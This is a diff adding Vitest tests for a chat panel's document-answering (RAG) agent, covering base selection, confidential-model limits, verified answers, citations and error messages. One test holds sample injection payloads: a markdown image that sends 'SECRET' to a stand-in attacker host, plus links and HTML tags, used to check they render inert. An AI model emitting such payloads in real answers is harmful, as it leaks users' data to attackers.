@@ -1,10 +1,23 @@
 import { render, screen, within } from '@testing-library/react'
 import userEvent from '@testing-library/user-event'
 import { afterEach, beforeEach, describe, expect, it, vi } from 'vitest'
-import { type CatalogModel, type Permission, type UsableModels, setCsrfToken } from '../../lib/api'
-import { messageFor } from '../../lib/errors'
+import {
+  type CatalogModel,
+  type Citation,
+  type Permission,
+  type UsableModels,
+  setCsrfToken,
+} from '../../lib/api'
+import { OUTCOME_MESSAGES, messageFor, partialAccessMessage } from '../../lib/errors'
 import { type Handler, apiError, callsTo, json, mockFetch, sse } from '../../test/fetch'
-import { GEMINI_MODEL, OPUS_MODEL, USABLE_DEFAULT_ONLY } from '../../test/fixtures'
+import {
+  GEMINI_MODEL,
+  KB_CONTRATS,
+  KB_RH,
+  OPUS_MODEL,
+  QWEN_MODEL,
+  USABLE_DEFAULT_ONLY,
+} from '../../test/fixtures'
 import { ChatPanel } from './ChatPanel'
 
 const ORG = 'org-acme'
@@ -374,5 +387,480 @@ describe('ChatPanel', () => {
     vi.spyOn(globalThis, 'fetch').mockRejectedValue(new TypeError('Failed to fetch'))
     render(<ChatPanel orgId={ORG} permissions={MEMBER} />)
     expect(await screen.findByRole('alert')).toHaveTextContent('Le serveur est injoignable.')
+  })
+})
+
+// --- Spec 004: the RAG agent ---------------------------------------------------------------------
+
+const RAG_STREAM = 'POST /api/agents/rag/stream'
+const RAG_MODELS = 'GET /api/agents/rag/models'
+const KB_LIST = 'GET /api/knowledge-bases'
+const MSG_ID = '0b9d2f5e-3c1a-4d7e-9f00-1a2b3c4d5e6f'
+const citationRoute = (n: number) =>
+  `GET /api/conversations/${THREAD}/messages/${MSG_ID}/citations/${n}`
+const ALICE: Permission[] = ['agents:use', 'knowledge_bases:use', 'organization:leave', 'organization:read']
+const RAG_AGENTS = json([
+  { name: 'assistant', description: 'General assistant' },
+  { name: 'rag', description: 'Answers from your documents' },
+])
+/** « RH » is confidential: Acme permits only the local model for it (AC-84). */
+const CONFIDENTIAL: UsableModels = {
+  models: [QWEN_MODEL],
+  default_model_id: null,
+  confidential_scope: true,
+  not_permitted_for_confidential: [OPUS_MODEL],
+}
+const STANDARD: UsableModels = {
+  models: [OPUS_MODEL, QWEN_MODEL],
+  default_model_id: OPUS_MODEL.id,
+  confidential_scope: false,
+  not_permitted_for_confidential: [],
+}
+
+const ev = (event: string, data: unknown) => `event: ${event}\ndata: ${JSON.stringify(data)}\n\n`
+const ragMetadata = ev('metadata', { thread_id: THREAD, model: ref(QWEN_MODEL) })
+const STEPS =
+  ev('step', { name: 'retrieval', status: 'start' }) +
+  ev('step', { name: 'retrieval', status: 'end', passages: 6, documents: 2 }) +
+  ev('step', { name: 'generation' })
+const VERIFICATION = ev('step', { name: 'verification' })
+const DONE = ev('done', {})
+/** The streamed draft: the raw text of the model, with its raw markers. */
+const DRAFT = ev('token', { text: 'Le préavis est de ' }) + ev('token', { text: 'trois mois [a1b2c3d4].' })
+const CITATION_1: Citation = {
+  n: 1,
+  chunk_id: 'a1b2c3d4-0000-4000-8000-000000000001',
+  document_id: 'doc-conges',
+  document_name: 'Politique-conges.pdf',
+  knowledge_base_id: KB_RH.id,
+  address: { location_kind: 'page', page_start: 4, page_end: 4, heading_path: ['Préavis'] },
+  text: 'Le préavis de départ est de trois mois.',
+}
+const final = (extra: Record<string, unknown> = {}) =>
+  ev('final', {
+    text: 'Le préavis est de 3 mois [1].',
+    outcome: 'answered',
+    citations: [CITATION_1],
+    message_id: MSG_ID,
+    ...extra,
+  })
+const ANSWERED = sse(ragMetadata + STEPS + DRAFT + VERIFICATION + final() + DONE)
+
+/** The chat's backend for Alice: the agents, her bases, the usable models of each scope. */
+function ragBackend(routes: Record<string, Handler | Handler[]>) {
+  return mockFetch({
+    'GET /api/agents': RAG_AGENTS,
+    [MODELS]: json(USABLE_DEFAULT_ONLY),
+    [KB_LIST]: json([KB_RH, KB_CONTRATS]),
+    [RAG_MODELS]: (call) =>
+      json(call.query.getAll('knowledge_base_ids').includes(KB_RH.id) ? CONFIDENTIAL : STANDARD)(
+        call,
+      ),
+    ...routes,
+  })
+}
+
+const basesGroup = () => screen.getByRole('group', { name: 'Bases de la conversation' })
+
+async function openRag() {
+  render(<ChatPanel orgId={ORG} permissions={ALICE} />)
+  await userEvent.selectOptions(await screen.findByRole('combobox', { name: 'Agent' }), 'rag')
+  await screen.findByRole('group', { name: 'Bases de la conversation' })
+}
+
+async function chooseBase(name: string) {
+  await userEvent.click(within(basesGroup()).getByRole('checkbox', { name: new RegExp(`^${name} `) }))
+}
+
+/** A stream answered piece by piece by the test, to look at the screen between the events. */
+function controlledStream() {
+  const encoder = new TextEncoder()
+  let controller: ReadableStreamDefaultController<Uint8Array> | null = null
+  const body = new ReadableStream<Uint8Array>({ start: (c) => void (controller = c) })
+  const control = () => {
+    if (controller === null) throw new Error('The stream was not started.')
+    return controller
+  }
+  return {
+    handler: (): Response =>
+      new Response(body, { status: 200, headers: { 'Content-Type': 'text/event-stream' } }),
+    push: (text: string) => control().enqueue(encoder.encode(text)),
+    end: () => control().close(),
+  }
+}
+
+describe('ChatPanel — agent RAG (spec 004)', () => {
+  it('agent RAG : bases lisibles, modèle local seul et explication, citations numérotées ouvrables', async () => {
+    // AC-84.
+    const spy = ragBackend({
+      [RAG_STREAM]: ANSWERED,
+      [citationRoute(1)]: json({
+        status: 'available',
+        citation: { ...CITATION_1, text: 'Passage relu : le préavis de départ est de trois mois.' },
+      }),
+    })
+    await openRag()
+
+    // Only Alice's bases (all readable), none chosen; no model asked before a base is chosen.
+    const boxes = within(basesGroup()).getAllByRole('checkbox')
+    expect(boxes).toHaveLength(2)
+    for (const b of boxes) expect(b).not.toBeChecked()
+    expect(within(basesGroup()).getByRole('checkbox', { name: 'RH (Confidentiel)' })).toBeInTheDocument()
+    expect(within(basesGroup()).getByRole('checkbox', { name: 'Contrats (Standard)' })).toBeInTheDocument()
+    expect(screen.getByText("Choisissez d'abord les bases de la conversation.")).toBeInTheDocument()
+    expect(callsTo(spy, RAG_MODELS)).toHaveLength(0)
+    await userEvent.type(screen.getByLabelText('Message'), 'Quel préavis ?')
+    expect(sendButton()).toBeDisabled()
+
+    await chooseBase('RH')
+
+    // The local model only, with the explanation of FR-70.
+    expect(await screen.findByText('Qwen3 1.7B (local)')).toBeInTheDocument()
+    expect(screen.queryByRole('combobox', { name: 'Modèle' })).not.toBeInTheDocument()
+    expect(
+      screen.getByText(
+        "Claude Opus 5.5 n'est pas permis pour les bases confidentielles dans votre organisation.",
+      ),
+    ).toBeInTheDocument()
+    expect(callsTo(spy, RAG_MODELS)[0].query.getAll('knowledge_base_ids')).toEqual([KB_RH.id])
+
+    await vi.waitFor(() => expect(sendButton()).toBeEnabled())
+    await userEvent.click(sendButton())
+
+    expect(await screen.findByText(/Le préavis est de 3 mois/)).toBeInTheDocument()
+    const [stream] = callsTo(spy, RAG_STREAM)
+    expect(stream.body).toEqual({
+      message: 'Quel préavis ?',
+      model_id: QWEN_MODEL.id,
+      knowledge_base_ids: [KB_RH.id],
+    })
+    expect(stream.headers.get('X-Organization-Id')).toBe(ORG)
+    // The conversation started: its bases and its model are shown, fixed.
+    expect(screen.getByText('Bases : RH')).toBeInTheDocument()
+    expect(screen.getByText('Modèle : Qwen3 1.7B (local) · Local (Ollama)')).toBeInTheDocument()
+    expect(screen.queryByRole('group', { name: 'Bases de la conversation' })).not.toBeInTheDocument()
+
+    // Numbered citations, opened on the passage (asked to the server at each opening).
+    const citations = screen.getByRole('list', { name: 'Citations' })
+    expect(within(citations).getAllByRole('listitem')).toHaveLength(1)
+    await userEvent.click(within(citations).getByRole('button', { name: /^\[1\] Politique-conges\.pdf/ }))
+    const region = await screen.findByRole('region', { name: 'Citation 1' })
+    expect(
+      await within(region).findByText('Passage relu : le préavis de départ est de trois mois.'),
+    ).toBeInTheDocument()
+    expect(within(region).getByText('Préavis › page 4')).toBeInTheDocument()
+    await userEvent.click(screen.getByRole('button', { name: 'Ouvrir la citation 1' }))
+    await vi.waitFor(() => expect(callsTo(spy, citationRoute(1))).toHaveLength(2))
+    expect(callsTo(spy, citationRoute(1))[0].headers.get('X-Organization-Id')).toBe(ORG)
+  })
+
+  it('bases et modèle figés après le premier message', async () => {
+    const spy = ragBackend({ [RAG_STREAM]: [ANSWERED, ANSWERED] })
+    await openRag()
+    await chooseBase('Contrats')
+    await chooseBase('RH')
+    await screen.findByText('Qwen3 1.7B (local)')
+
+    await send('Quel préavis ?')
+    await screen.findByText('Bases : RH, Contrats')
+    await send('Et pour un cadre ?')
+    await vi.waitFor(() => expect(callsTo(spy, RAG_STREAM)).toHaveLength(2))
+
+    expect(callsTo(spy, RAG_STREAM).map((c) => c.body)).toEqual([
+      {
+        message: 'Quel préavis ?',
+        model_id: QWEN_MODEL.id,
+        knowledge_base_ids: [KB_CONTRATS.id, KB_RH.id],
+      },
+      { message: 'Et pour un cadre ?', thread_id: THREAD },
+    ])
+  })
+
+  it('le texte diffusé est remplacé par la réponse vérifiée', async () => {
+    // AC-60 with the case of AC-53: facts without any valid citation.
+    const stream = controlledStream()
+    ragBackend({ [RAG_STREAM]: stream.handler })
+    await openRag()
+    await chooseBase('Contrats')
+    await screen.findByRole('combobox', { name: 'Modèle' })
+
+    await send('Quel est le chiffre d’affaires ?')
+    stream.push(
+      ragMetadata +
+        STEPS +
+        ev('token', { text: "Le chiffre d'affaires est de " }) +
+        ev('token', { text: '12 millions [a1b2c3d4].' }),
+    )
+
+    // While it streams, the draft is shown as it comes.
+    expect(
+      await screen.findByText("Le chiffre d'affaires est de 12 millions [a1b2c3d4]."),
+    ).toBeInTheDocument()
+
+    stream.push(VERIFICATION + final({ text: '', outcome: 'no_source', citations: [] }) + DONE)
+    stream.end()
+
+    expect(await screen.findByText(OUTCOME_MESSAGES.no_source)).toBeInTheDocument()
+    expect(
+      "Je n'ai pas trouvé de source vérifiable pour répondre à cette question.",
+    ).toBe(OUTCOME_MESSAGES.no_source)
+    expect(screen.queryByText(/12 millions/)).not.toBeInTheDocument()
+    expect(screen.queryByRole('list', { name: 'Citations' })).not.toBeInTheDocument()
+    expect(screen.queryByRole('alert')).not.toBeInTheDocument()
+  })
+
+  it('la réponse vérifiée remplace un brouillon différent', async () => {
+    // The verified answer keeps one marker per kept citation ([1]), never the draft's raw markers.
+    ragBackend({ [RAG_STREAM]: ANSWERED })
+    await openRag()
+    await chooseBase('RH')
+    await screen.findByText('Qwen3 1.7B (local)')
+
+    await send('Quel préavis ?')
+
+    expect(await screen.findByText(/Le préavis est de 3 mois/)).toHaveTextContent(
+      'Le préavis est de 3 mois [1].',
+    )
+    expect(screen.queryByText(/trois mois/)).not.toBeInTheDocument()
+    expect(screen.queryByText(/a1b2c3d4/)).not.toBeInTheDocument()
+  })
+
+  it('réponse piégée affichée en texte brut, aucune requête', async () => {
+    // AC-74 in the chat: the draft and the verified answer hold a remote image and a link.
+    const image = '![x](https://attaquant.example/?d=SECRET)'
+    const link = '[site](https://attaquant.example)'
+    const html = '<img src="https://attaquant.example/p.png"><a href="https://attaquant.example">a</a>'
+    const stream = controlledStream()
+    const spy = ragBackend({ [RAG_STREAM]: stream.handler })
+    await openRag()
+    await chooseBase('RH')
+    await screen.findByText('Qwen3 1.7B (local)')
+    const { length: before } = spy.mock.calls
+
+    await send('Quel préavis ?')
+    stream.push(ragMetadata + STEPS + ev('token', { text: `Brouillon ${image} ${html}` }))
+    expect(await screen.findByText(`Brouillon ${image} ${html}`)).toBeInTheDocument()
+    expect(document.querySelector('img, a, script')).toBeNull()
+
+    stream.push(VERIFICATION + final({ text: `Vérifiée ${image} ${link} ${html} [1].` }) + DONE)
+    stream.end()
+
+    const answer = await screen.findByText(/^Vérifiée/)
+    expect(answer).toHaveTextContent(`Vérifiée ${image} ${link} ${html} [1].`)
+    expect(document.querySelector('img, a, script, iframe')).toBeNull()
+    expect(screen.queryByRole('link')).not.toBeInTheDocument()
+    // Only the stream itself: no request to the remote host.
+    expect(spy.mock.calls.length - before).toBe(1)
+  })
+
+  it("étapes affichées dans l'ordre", async () => {
+    ragBackend({ [RAG_STREAM]: ANSWERED })
+    await openRag()
+    await chooseBase('RH')
+    await screen.findByText('Qwen3 1.7B (local)')
+
+    await send('Quel préavis ?')
+
+    const steps = await screen.findByRole('list', { name: 'Étapes' })
+    await screen.findByText(/Le préavis est de 3 mois/)
+    expect(within(steps).getAllByRole('listitem').map((li) => li.textContent)).toEqual([
+      'Recherche dans les documents…',
+      '6 passages trouvés dans 2 documents',
+      'Génération de la réponse…',
+      'Vérification des citations…',
+    ])
+  })
+
+  it('aucun modèle permis : contacter un administrateur', async () => {
+    // AC-68: none of Acme's allowed models is permitted for confidential bases.
+    const spy = ragBackend({
+      [RAG_MODELS]: json({
+        models: [],
+        default_model_id: null,
+        confidential_scope: true,
+        not_permitted_for_confidential: [OPUS_MODEL],
+      }),
+    })
+    await openRag()
+    await chooseBase('RH')
+
+    expect(
+      await screen.findByText(
+        "Aucun modèle n'est permis pour les bases confidentielles dans votre organisation. Contactez un administrateur.",
+      ),
+    ).toBeInTheDocument()
+    await userEvent.type(screen.getByLabelText('Message'), 'Quel préavis ?{Enter}')
+    expect(sendButton()).toBeDisabled()
+    expect(callsTo(spy, RAG_STREAM)).toHaveLength(0)
+  })
+
+  it.each([
+    [
+      'no_source',
+      STEPS + ev('token', { text: 'Sans source.' }) + VERIFICATION,
+    ],
+    [
+      'no_documents',
+      ev('step', { name: 'retrieval', status: 'start' }) +
+        ev('step', { name: 'retrieval', status: 'end', passages: 0, documents: 0 }) +
+        VERIFICATION,
+    ],
+  ] as const)('issues no_source et no_documents [%s]', async (outcome, events) => {
+    ragBackend({
+      [RAG_STREAM]: sse(
+        ragMetadata + events + final({ text: '', outcome, citations: [] }) + DONE,
+      ),
+    })
+    await openRag()
+    await chooseBase('Contrats')
+    await screen.findByRole('combobox', { name: 'Modèle' })
+
+    await send('Une question')
+
+    expect(await screen.findByText(OUTCOME_MESSAGES[outcome])).toBeInTheDocument()
+    expect(screen.queryByText('Sans source.')).not.toBeInTheDocument()
+    expect(screen.queryByRole('list', { name: 'Citations' })).not.toBeInTheDocument()
+    expect(screen.queryByRole('alert')).not.toBeInTheDocument()
+  })
+
+  it("aucun passage : l'étape le dit", async () => {
+    ragBackend({
+      [RAG_STREAM]: sse(
+        ragMetadata +
+          ev('step', { name: 'retrieval', status: 'start' }) +
+          ev('step', { name: 'retrieval', status: 'end', passages: 0, documents: 0 }) +
+          final({ text: '', outcome: 'no_documents', citations: [] }) +
+          DONE,
+      ),
+    })
+    await openRag()
+    await chooseBase('Contrats')
+    await screen.findByRole('combobox', { name: 'Modèle' })
+
+    await send('Une question')
+
+    await screen.findByText(OUTCOME_MESSAGES.no_documents)
+    expect(
+      within(screen.getByRole('list', { name: 'Étapes' }))
+        .getAllByRole('listitem')
+        .map((li) => li.textContent),
+    ).toEqual(['Recherche dans les documents…', 'Aucun passage trouvé'])
+  })
+
+  it("avertissement d'accès partiel", async () => {
+    // FR-47: Alice can still read 1 of the 2 bases of the conversation.
+    ragBackend({
+      [RAG_STREAM]: sse(
+        ragMetadata +
+          ev('notice', { code: 'partial_access', readable: 1, total: 2 }) +
+          STEPS +
+          DRAFT +
+          VERIFICATION +
+          final() +
+          DONE,
+      ),
+    })
+    await openRag()
+    await chooseBase('RH')
+    await screen.findByText('Qwen3 1.7B (local)')
+
+    await send('Quel préavis ?')
+
+    expect(
+      await screen.findByText(partialAccessMessage({ readable: 1, total: 2 })),
+    ).toBeInTheDocument()
+    expect(
+      screen.getByText(
+        "Vous n'avez plus accès à 1 des 2 bases de cette conversation. La réponse ne porte que sur celles que vous pouvez encore lire.",
+      ),
+    ).toBeInTheDocument()
+    expect(await screen.findByText(/Le préavis est de 3 mois/)).toBeInTheDocument()
+  })
+
+  it.each([
+    ['knowledge_base_not_found', 404],
+    ['not_a_knowledge_base_member', 403],
+    ['knowledge_bases_required', 422],
+    ['conversation_knowledge_bases_fixed', 409],
+    ['no_readable_knowledge_base', 409],
+    ['model_not_confidential', 403],
+    ['no_confidential_model', 409],
+    ['conversation_model_not_confidential', 409],
+    ['embedding_model_unavailable', 503],
+  ] as const)('refus avant le flux : message propre au code [%s]', async (code, status) => {
+    const spy = ragBackend({ [RAG_STREAM]: apiError(status, code, 'Raw server message.') })
+    await openRag()
+    await chooseBase('RH')
+    await screen.findByText('Qwen3 1.7B (local)')
+
+    await send('Quel préavis ?')
+
+    expect(await screen.findByRole('alert')).toHaveTextContent(messageFor(code))
+    expect(screen.queryByText(/Raw server message/)).not.toBeInTheDocument()
+    // Refused before the stream: no conversation started, the bases may still be changed.
+    expect(basesGroup()).toBeInTheDocument()
+    expect(screen.queryByRole('list', { name: 'Étapes' })).not.toBeInTheDocument()
+    expect(callsTo(spy, RAG_STREAM)).toHaveLength(1)
+  })
+
+  it.each([
+    ['final mal formé', ev('final', { text: 'Vérifié ?', outcome: 'bogus', citations: [], message_id: MSG_ID })],
+    ['final aux citations mal formées', final({ citations: [{ ...CITATION_1, n: 0 }] })],
+    ['final absent', ''],
+  ])('done sans final valide : une erreur, jamais le brouillon [%s]', async (_case, last) => {
+    // Decided after T056: the streamed text is an unverified draft; it never stays on screen.
+    ragBackend({ [RAG_STREAM]: sse(ragMetadata + STEPS + DRAFT + VERIFICATION + last + DONE) })
+    await openRag()
+    await chooseBase('RH')
+    await screen.findByText('Qwen3 1.7B (local)')
+
+    await send('Quel préavis ?')
+
+    expect(await screen.findByRole('alert')).toHaveTextContent(messageFor('agent_error'))
+    expect(screen.queryByText(/trois mois/)).not.toBeInTheDocument()
+    expect(screen.queryByText(/a1b2c3d4/)).not.toBeInTheDocument()
+    expect(screen.queryByText(/Vérifié/)).not.toBeInTheDocument()
+    expect(screen.queryByRole('list', { name: 'Citations' })).not.toBeInTheDocument()
+  })
+
+  it('erreur pendant le flux : son message, jamais le brouillon', async () => {
+    ragBackend({
+      [RAG_STREAM]: sse(
+        ragMetadata +
+          STEPS +
+          DRAFT +
+          ev('error', { code: 'model_unavailable', message: 'Ollama secret details' }) +
+          DONE,
+      ),
+    })
+    await openRag()
+    await chooseBase('RH')
+    await screen.findByText('Qwen3 1.7B (local)')
+
+    await send('Quel préavis ?')
+
+    expect(await screen.findByRole('alert')).toHaveTextContent(
+      'Le modèle Qwen3 1.7B (local) est momentanément indisponible.',
+    )
+    expect(screen.queryByText(/trois mois/)).not.toBeInTheDocument()
+    expect(screen.queryByText(/secret/)).not.toBeInTheDocument()
+  })
+
+  it('Nouveau : les bases sont à choisir de nouveau', async () => {
+    const spy = ragBackend({ [RAG_STREAM]: ANSWERED })
+    await openRag()
+    await chooseBase('RH')
+    await screen.findByText('Qwen3 1.7B (local)')
+    await send('Quel préavis ?')
+    await screen.findByText('Bases : RH')
+
+    await userEvent.click(screen.getByRole('button', { name: 'Nouveau' }))
+
+    await screen.findByRole('group', { name: 'Bases de la conversation' })
+    expect(within(basesGroup()).getByRole('checkbox', { name: 'RH (Confidentiel)' })).not.toBeChecked()
+    expect(screen.getByText("Choisissez d'abord les bases de la conversation.")).toBeInTheDocument()
+    expect(screen.queryByText('Bases : RH')).not.toBeInTheDocument()
+    expect(screen.queryByText(/Le préavis est de 3 mois/)).not.toBeInTheDocument()
+    await vi.waitFor(() => expect(callsTo(spy, KB_LIST)).toHaveLength(2))
   })
 })
